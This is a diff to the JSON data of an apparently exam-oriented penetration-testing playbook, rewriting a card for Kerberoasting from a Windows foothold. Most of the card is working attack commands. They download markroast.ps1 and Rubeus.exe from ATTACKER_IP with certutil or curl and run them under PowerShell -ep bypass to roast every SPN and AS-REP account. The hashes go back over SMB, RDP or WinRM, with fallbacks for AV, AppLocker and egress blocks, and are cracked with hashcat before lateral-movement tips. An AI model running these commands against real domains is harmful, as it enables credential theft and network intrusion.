@@ -16785,7 +16785,8 @@
       "v3-wpe-0",
       "Windows situational awareness"
      ]
-    ]
+    ],
+    "section": "WHEN TO USE"
    }
   ],
   "links": [
@@ -17238,7 +17239,8 @@
       "v3-sa-37",
       "Run winPEAS"
      ]
-    ]
+    ],
+    "section": "WHEN TO USE"
    }
   ],
   "alternatives": [
@@ -22749,73 +22751,169 @@
   "kind": "check",
   "workflow": true,
   "title": "Markroast — Kerberoast from a Windows foothold",
-  "description": "Already on a domain-joined Windows box with any valid domain cred? This is the faster route: serve ~/evil over HTTP, pull markroast.ps1 + Rubeus.exe to the box, roast on-host, then SMB the hash files back to Kali to crack. No local admin needed.",
+  "description": "Drives Rubeus.exe on-host through your markroast wrapper: transfer it to the box, roast every SPN account, bring the hash files back and crack them on Kali. RC4 and AES land in separate hashcat-mode files. No local admin needed.",
   "objective": "Roast every SPN account (and optionally AS-REP accounts) through Rubeus/markroast from a Windows foothold, exfil the hashes back to Kali and crack them.",
   "commands": [
    {
+    "section": "WHEN TO USE",
+    "step": true,
+    "cmd": "",
+    "explanation": "When to pick this over the main Kerberoasting card: you're already on a domain-joined Windows box (any domain cred). Skips a Kali round-trip. From Kali, use the main Kerberoasting card."
+   },
+   {
+    "section": "TRANSFER",
+    "env": "kali",
     "cmd": "cd ~/evil && python3 -m http.server 8081",
-    "explanation": "Serve ~/evil over HTTP. markroast.ps1 and Rubeus.exe are already staged there. Leave this running in its own terminal.",
-    "env": "kali"
-   },
-   {
-    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/markroast.ps1 %TEMP%\\markroast.ps1 && certutil -urlcache -f http://ATTACKER_IP:8081/Rubeus.exe %TEMP%\\Rubeus.exe\"",
-    "explanation": "On your Windows foothold: pull both files into %TEMP%. markroast auto-discovers Rubeus.exe when it sits in the same folder, so no -RubeusPath flag needed.",
-    "env": "windows"
-   },
-   {
-    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Scope stats",
-    "explanation": "Recon only: lists every Kerberoastable account with encryption type and PwdLastSet, no TGS requested, nothing logged as a ticket request. Decides whether the full roast is worth it.",
-    "env": "windows"
-   },
-   {
-    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Auto -Scope all -HashFile $env:TEMP\\markroast_hashes",
-    "explanation": "The real roast: requests every SPN account's TGS and writes markroast_hashes.m13100.txt (RC4) and .m19700.txt (AES256) into %TEMP%, one file per hashcat mode so a cracking run never mixes modes.",
-    "env": "windows"
+    "explanation": "Serve ~/evil, where markroast.ps1 and Rubeus.exe are staged. The cmd and PowerShell routes pull from it, and it is the RDP fallback. Leave it running."
    }
   ],
   "alternatives": [
    {
-    "cmd": "impacket-smbserver s ~/evil -smb2support -username k -password k",
-    "explanation": "Exfil share: start a quick SMB server over ~/evil so the Windows box can copy the hash files straight back to Kali. Leave it running.",
-    "env": "kali"
-   },
-   {
-    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\markroast_hashes.m13100.txt \\\\ATTACKER_IP\\s\\ && copy %TEMP%\\markroast_hashes.m19700.txt \\\\ATTACKER_IP\\s\\\"",
-    "explanation": "On the box: mount the share and copy both hash files back - they land in ~/evil on Kali. Skip the m19700 copy if the roast produced no AES hashes.",
-    "env": "windows"
-   },
-   {
-    "cmd": "hashcat -m 13100 ~/evil/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "Crack the RC4 TGS hashes first - orders of magnitude faster than AES. Plain rockyou gets most exam service accounts.",
-    "env": "kali"
-   },
-   {
-    "cmd": "hashcat -m 19700 ~/evil/markroast_hashes.m19700.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "AES256 TGS, if any came back. Slower but the same wordlist still cracks weak service passwords. Use -m 19600 for AES128.",
-    "env": "kali"
-   },
-   {
-    "cmd": "hashcat -m 13100 ~/evil/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
-    "explanation": "Rockyou exhausted on RC4? Rerun with best64 for the obvious mutations (Password1!, Summer2024). OneRuleToRuleThemAll is the heavier follow-up - background it and move on.",
-    "env": "kali"
-   },
-   {
-    "cmd": "powershell -ep bypass -f $env:TEMP\\markroast.ps1 -Auto -Scope asrep -HashFile $env:TEMP\\markroast_hashes",
-    "explanation": "AS-REP sibling - accounts with DontRequirePreauth, no valid creds needed at all. Writes markroast_hashes.m18200.txt; copy it back the same way and crack with -m 18200.",
-    "env": "windows"
-   },
-   {
-    "cmd": "hashcat -m 18200 ~/evil/markroast_hashes.m18200.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "Crack the AS-REP hashes. Note 13100 vs 18200 - same `$krb5...$23$` prefix but different hashcat modes; markroast tracks the real mode per account so the files are never mixed.",
-    "env": "kali"
-   },
-   {
+    "section": "TRANSFER",
+    "route": "RDP",
+    "step": true,
+    "env": "kali",
     "cmd": "",
-    "explanation": "Every crack: add the service account to Loot as a domain password cred, set it Active, then re-run spray and BloodHound - the SPN name hints at the next move (MSSQLSvc -> SQL on that host, http/web* -> IIS app-pool, *backup* -> Backup Operators / ntds.dit).",
-    "step": true
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)"
+   },
+   {
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "env": "kali",
+    "useWhen": "Remmina is not set up",
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil"
+   },
+   {
+    "section": "TRANSFER",
+    "route": "RDP",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\markroast.ps1 %TEMP%\\markroast.ps1 && copy \\\\tsclient\\evil\\Rubeus.exe %TEMP%\\Rubeus.exe\"",
+    "explanation": "RDP: both files from the shared drive into your own Temp"
+   },
+   {
+    "section": "TRANSFER",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/markroast.ps1 %TEMP%\\markroast.ps1 && certutil -urlcache -f http://ATTACKER_IP:8081/Rubeus.exe %TEMP%\\Rubeus.exe\"",
+    "explanation": "HTTP from Kali when the share is not there"
+   },
+   {
+    "section": "TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/markroast.ps1 %TEMP%\\markroast.ps1 && certutil -urlcache -f http://ATTACKER_IP:8081/Rubeus.exe %TEMP%\\Rubeus.exe\"",
+    "explanation": "Pull both files from Kali into Temp"
+   },
+   {
+    "section": "TRANSFER",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "certutil is blocked (AV / AppLocker)",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/markroast.ps1 -o %TEMP%\\markroast.ps1 && curl http://ATTACKER_IP:8081/Rubeus.exe -o %TEMP%\\Rubeus.exe\"",
+    "explanation": "curl.exe ships with Windows 10 / Server 2019 and later"
+   },
+   {
+    "section": "TRANSFER",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "the box cannot reach Kali on 8081 (egress filtered)",
+    "cmd": "upload /home/mark/evil/markroast.ps1 C:/Users/<USER>/AppData/Local/Temp/markroast.ps1",
+    "explanation": "evil-winrm carries the file over WinRM - no HTTP needed. Repeat for Rubeus.exe"
+   },
+   {
+    "section": "TRANSFER",
+    "cmd": "cmd /c \"dir %TEMP%\\markroast.ps1 %TEMP%\\Rubeus.exe\"",
+    "explanation": "Both files listed = transfer done. File Not Found = go back a step"
+   },
+   {
+    "section": "RUN",
+    "cmd": "cmd /c \"powershell -ep bypass -f %TEMP%\\markroast.ps1 -Scope stats -RubeusPath %TEMP%\\Rubeus.exe\"",
+    "explanation": "Recon only: every Kerberoastable account with its encryption type and PwdLastSet. No TGS requested, nothing logged as a ticket request. Zero accounts = nothing to roast"
+   },
+   {
+    "section": "RUN",
+    "cmd": "cmd /c \"powershell -ep bypass -f %TEMP%\\markroast.ps1 -Auto -Scope all -RubeusPath %TEMP%\\Rubeus.exe -HashFile %TEMP%\\markroast_hashes\"",
+    "explanation": "The roast: every SPN account's TGS, written to %TEMP% as markroast_hashes.m13100.txt (RC4) and .m19700.txt (AES256) - one file per hashcat mode"
+   },
+   {
+    "section": "RUN",
+    "cmd": "cmd /c \"powershell -ep bypass -f %TEMP%\\markroast.ps1 -Auto -Scope asrep -RubeusPath %TEMP%\\Rubeus.exe -HashFile %TEMP%\\markroast_hashes\"",
+    "explanation": "AS-REP sibling, same run: accounts with DontRequirePreauth. Adds markroast_hashes.m18200.txt"
+   },
+   {
+    "section": "RUN",
+    "route": "RDP",
+    "cmd": "cmd /c \"copy %TEMP%\\markroast_hashes.* \\\\tsclient\\evil\\\"",
+    "explanation": "RDP: every hash file back to ~/evil through the shared drive"
+   },
+   {
+    "section": "RUN",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "env": "kali",
+    "cmd": "impacket-smbserver s ~/evil -smb2support -username k -password k",
+    "explanation": "On Kali: an SMB share over ~/evil for the hash files to land in. Leave it running"
+   },
+   {
+    "section": "RUN",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
+    "cmd": "cmd /c \"net use \\\\ATTACKER_IP\\s /user:k k && copy %TEMP%\\markroast_hashes.* \\\\ATTACKER_IP\\s\\\"",
+    "explanation": "Every hash file back to ~/evil over SMB"
+   },
+   {
+    "section": "RUN",
+    "route": "PowerShell (evil-winrm)",
+    "fallback": true,
+    "useWhen": "outbound SMB (445) is blocked",
+    "cmd": "download C:/Users/<USER>/AppData/Local/Temp/markroast_hashes.m13100.txt /home/mark/evil/markroast_hashes.m13100.txt",
+    "explanation": "evil-winrm pulls it over WinRM. Repeat for .m19700 and .m18200"
+   },
+   {
+    "section": "CRACK",
+    "env": "kali",
+    "cmd": "hashcat -m 13100 ~/evil/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "RC4 TGS first. Plain rockyou cracks most exam service accounts"
+   },
+   {
+    "section": "CRACK",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "rockyou is exhausted",
+    "cmd": "hashcat -m 13100 ~/evil/markroast_hashes.m13100.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/best64.rule",
+    "explanation": "best64 for the obvious mutations (Password1!, Summer2024). OneRuleToRuleThemAll is the heavier follow-up - background it"
+   },
+   {
+    "section": "CRACK",
+    "env": "kali",
+    "cmd": "hashcat -m 19700 ~/evil/markroast_hashes.m19700.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "AES256 TGS, if any came back. Use -m 19600 for AES128"
+   },
+   {
+    "section": "CRACK",
+    "env": "kali",
+    "cmd": "hashcat -m 18200 ~/evil/markroast_hashes.m18200.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "AS-REP. Same $krb5...$23$ prefix as Kerberoast RC4 but a different mode - markroast keeps them in separate files"
+   },
+   {
+    "section": "NEXT",
+    "step": true,
+    "cmd": "",
+    "explanation": "Every crack: add the service account to Loot as a domain password cred, set it Active, then re-run spray and BloodHound. The SPN name hints at the next move (MSSQLSvc -> SQL on that host, http/web* -> IIS app-pool, *backup* -> Backup Operators / ntds.dit)."
    }
   ],
-  "expected": "markroast summary table ranked by crackability (RC4 before AES), one hash file per mode written next to the script, and one `iwr -Method Put ...` line per file printed. On Kali the hash files arrive at the markserve upload dir; hashcat shows `Cracked` with the service-account password.",
+  "expected": "markroast prints a summary ranked by crackability (RC4 before AES) and writes one hash file per hashcat mode into %TEMP% (markroast_hashes.m13100.txt, .m19700.txt, and .m18200.txt for AS-REP). Copied back, they sit in ~/evil; hashcat shows `Cracked` with the service-account password.",
   "interpretation": "The RC4/AES split matters - hashcat silently wastes time on mismatched modes in one file. markroast tracks each hash's real `$krb5tgs$<N>$` prefix (not the account's advertised etype, which lies on Server 2019+). If markroast parses zero accounts it prints the first lines of raw Rubeus output - usually a Kerberos time-skew or a rejected credential.",
   "decision": [
    {
@@ -22862,7 +22960,7 @@
   "tools": [
    "markroast.ps1",
    "Rubeus.exe",
-   "markserve",
+   "impacket-smbserver",
    "hashcat"
   ],
   "links": [
@@ -22875,7 +22973,14 @@
     "url": "https://github.com/GhostPack/Rubeus"
    }
   ],
-  "tabSection": "Get new creds from the domain"
+  "tabSection": "Get new creds from the domain",
+  "pickerLabel": "I am on the box via",
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v3-ad-4",
